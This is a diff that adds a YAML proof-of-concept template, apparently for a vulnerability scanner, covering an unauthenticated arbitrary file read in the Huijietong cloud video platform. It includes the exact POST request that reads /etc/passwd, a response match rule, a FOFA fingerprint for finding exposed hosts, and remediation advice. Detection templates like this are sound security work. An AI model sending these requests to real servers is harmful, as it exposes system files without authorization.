@@ -1,0 +1,85 @@
+Id:
+VulnIde: 'vuln-Tss-0011-2'
+Name: '会捷通云视讯平台存在未授权任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/fileDownloadaction=downloadBackupFile'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      fullPath=/etc/passwd
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】会捷通云视讯平台存在未授权任意文件读取漏洞
+
+  漏洞描述
+
+  会捷通云视讯平台存在未授权任意文件读取漏洞，可通过POST函数进行任意文件读取
+
+  漏洞影响
+
+  会捷通云视讯平台
+
+  FOFA
+
+  body="/him/api/rest/v1.0/node/role
+
+  漏洞复现
+
+  无需登录、可未授权读取服务器所有文件
+
+  通过访问漏洞url：
+
+  /
+
+  fileDownload
+
+  action
+
+  =
+
+  downloadBackupFile
+
+  再通过载体“fullPath=”即可进行任意文件读取
+
+
+  POST /fileDownloadaction=downloadBackupFile HTTP/1.1
+  Host: x.x.x.x
+  Content-Length: 20
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 11_2_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36 Edg/89.0.774.57
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Accept: */*
+  Origin: http://x.x.x.x
+  Referer: http://x.x.x.x
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en;q=0.8,en-GB;q=0.7,en-US;q=0.6,pl;q=0.5
+  Connection: close
+  fullPath=/etc/passwd
+  【判定依据】请求体里引用了 `/etc/passwd`（Linux /etc/passwd 首行），响应出现该文件内容特征即判定。
+  【已知边界】只读不写、无副作用；目标对文件参数做了白名单/协议限制时不命中。
+  【语料来源】xsssql（xsssql/aid-905）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://x.x.x.x'
+PocType: yaml
+PocNum: 1
+Hash: ""
